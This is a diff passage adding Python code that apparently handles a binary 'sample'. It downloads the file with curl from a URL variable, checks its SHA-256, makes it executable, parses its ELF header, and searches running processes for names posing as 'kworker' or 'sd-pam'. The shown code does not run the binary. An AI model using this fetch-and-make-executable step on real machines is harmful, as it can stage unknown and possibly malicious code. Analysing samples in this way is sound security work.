@@ -1,0 +1,26 @@
+out('V102GB INT '+INT+' T '+time.ctime())
+def h():
+	try:
+		return hashlib.sha256(open(S,'rb').read()).hexdigest()
+	except:
+		return ''
+if os.path.exists(S) and os.path.getsize(S)==SZ and h()==SHA:
+	out('SAMPLE reuse')
+else:
+	o=sh('curl -sS -m 180 -o '+S+' '+URL+' 2>&1')
+	out('DL '+str(o)[:200])
+out('SAMPLE '+str(os.path.getsize(S) if os.path.exists(S) else -1)+' '+h()+' OK '+str(h()==SHA))
+if h()!=SHA:
+	out('V102_SAMPLE_GONE');cl();sys.exit(0)
+try:
+	os.chmod(S,0755)
+except:
+	pass
+try:
+	d=open(S,'rb').read(64)
+	out('ELF '+repr(struct.unpack('<2sHHIQQQIHHHHHH',d[:64])))
+except Exception as e:
+	out('ELFERR '+str(e))
+o=sh('ps -eo pid,ppid,comm,args | grep -iE "sd-pam|kworker|ac0e" | grep -v "kworker/"')
+
+out('PS '+repr(o)[:600])
